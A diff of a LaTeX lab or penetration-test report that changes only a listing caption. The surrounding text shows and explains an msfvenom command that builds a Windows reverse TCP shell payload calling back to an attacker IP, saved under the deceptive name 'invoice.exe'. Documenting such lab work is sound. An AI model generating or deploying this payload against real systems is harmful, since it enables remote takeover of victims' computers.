@@ -127,7 +127,7 @@ every node/.style={draw, rectangle, rounded corners, minimum width=3cm, minimum 
 % ─────────────────────────────────────────────
 \subsection{Payload Generation}
 The attack began on the Kali machine with the creation of a malicious Windows executable using \texttt{msfvenom}. The command used was:
-\begin{lstlisting}[language=bash, caption=Generating the reverse TCP payload with msfvenom]
+\begin{lstlisting}[language=bash, caption={Generating the reverse TCP payload with msfvenom}]
 msfvenom -p windows/shell_reverse_tcp LHOST=192.168.29.114 LPORT=4444 -f exe > invoice.exe
 \end{lstlisting}
 Each argument in this command serves a specific purpose. The \texttt{-p} flag selects the payload module — \texttt{windows/shell\_reverse\_tcp} is a single-stage payload that, when executed on a Windows host, opens a TCP socket and connects back to the IP and port provided. \texttt{LHOST} is set to the attacker's IP address so the victim knows where to call home. \texttt{LPORT=4444} specifies the port that will be listening for that incoming connection. The \texttt{-f exe} flag tells \texttt{msfvenom} to package everything into a standard Windows PE executable, and the output is redirected into a file named \texttt{invoice.exe}.
